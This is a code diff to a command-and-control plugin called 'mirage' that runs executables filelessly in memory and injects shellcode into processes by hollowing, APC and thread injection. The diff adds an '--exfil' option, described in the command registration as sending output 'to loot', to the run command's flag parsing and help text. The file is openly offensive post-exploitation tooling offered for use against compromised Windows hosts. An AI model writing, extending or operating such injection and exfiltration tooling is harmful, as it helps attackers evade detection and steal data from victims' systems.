@@ -3,7 +3,7 @@
 Load with:  script load /path/to/mirage/mirage.py   (or in Maelstrom MOP: script load ...)
 
 Commands (inside an x64 agent session):
-  mirage run <local.exe> [skeleton.exe] [--tech cascade|apc|thread|hollow] [--timeout SEC] [--map section|va] [--block-dll] [args...]
+  mirage run <local.exe> [skeleton.exe] [--tech cascade|apc|thread|hollow] [--timeout SEC] [--map section|va] [--block-dll] [--exfil] [args...]
   mirage spawn <local.bin> [tech] [skel.exe] [--variant 1-8] [--block-dll]
   mirage inject <pid> <local.bin> [tech] [--variant 1-8]
 
@@ -74,13 +74,15 @@ def _enc_rec(raw):
 
 def _parse_flags(toks):
     """Return (flags_dict, positionals)."""
-    opts = {"tech": None, "timeout": None, "map": "section", "blockdll": False, "variant": None, "skel": ""}
+    opts = {"tech": None, "timeout": None, "map": "section", "blockdll": False, "exfil": False, "variant": None, "skel": ""}
     pos = []
     i = 0
     while i < len(toks):
         t = toks[i]
         if t == "--block-dll":
             opts["blockdll"] = True; i += 1; continue
+        if t == "--exfil":
+            opts["exfil"] = True; i += 1; continue
         if t in ("--tech", "--method") and i + 1 < len(toks):
             opts["tech"] = toks[i + 1].lower(); i += 2; continue
         if t.startswith("--tech=") or t.startswith("--method="):
@@ -102,7 +104,7 @@ def mirage_run(demonID, *param):
     opts, pos = _parse_flags(list(param or []))
     if not pos or pos[0].lower() == "help":
         d.ConsoleWrite(d.CONSOLE_INFO,
-            "mirage run <local.exe on operator> [skeleton.exe] [--tech cascade|apc|thread|hollow] [--timeout SEC] [--map section|va] [--block-dll] [args...]")
+            "mirage run <local.exe on operator> [skeleton.exe] [--tech cascade|apc|thread|hollow] [--timeout SEC] [--map section|va] [--block-dll] [--exfil] [args...]")
         return False
     tech = opts["tech"] or "cascade"
     if tech not in ("cascade", "apc", "thread", "hollow"):
@@ -122,7 +124,8 @@ def mirage_run(demonID, *param):
             rest_args.append(tok)
     timeout_ms = max(1, min(60, int(opts["timeout"] or 20))) * 1000
     argstr = " ".join(_quote_arg(a) for a in rest_args)
-    flags = b"blockdll\x00" if opts["blockdll"] else b"\x00"
+    run_flags = ",".join(f for f, on in (("blockdll", opts["blockdll"]), ("exfil", opts["exfil"])) if on)
+    flags = (run_flags + "\x00").encode("latin1")
     fields = [
         host.encode("utf-8") + b"\x00",
         argstr.encode("utf-8") + b"\x00",
@@ -214,7 +217,7 @@ def mirage_inject(demonID, *param):
     return _run_shellcode(demonID, False, param)
 
 
-RegisterCommand(mirage_run, "mirage", "run", "Run native x64 EXE fileless in RAM with stdout/stderr capture (--tech cascade|apc|thread|hollow)", 0, "<local.exe> [skeleton.exe] [--tech ...] [--block-dll]", "mirage run /tmp/tool.exe --tech cascade")
+RegisterCommand(mirage_run, "mirage", "run", "Run native x64 EXE fileless in RAM with stdout/stderr capture and optional --exfil to loot (--tech cascade|apc|thread|hollow)", 0, "<local.exe> [skeleton.exe] [--tech ...] [--block-dll]", "mirage run /tmp/tool.exe --tech cascade")
 RegisterCommand(mirage_spawn, "mirage", "spawn", "Spawn skeleton and execute shellcode filelessly (thread/apc/cascade/p3/p3nt/wth/pool)", 0, "<local.bin> [tech] [skel.exe] [--variant N] [--block-dll]", "mirage spawn /tmp/sc.bin p3 --block-dll")
 RegisterCommand(mirage_inject, "mirage", "inject", "Inject shellcode file into existing PID (thread/ntcreate/apc/wth/pool)", 0, "<pid> <local.bin> [tech] [--variant N]", "mirage inject 1234 /tmp/sc.bin wth")
 RegisterModule("mirage", "Mirage fileless RunPE + shellcode injection BOFs", "API Only", "mirage run", "mirage run", "")
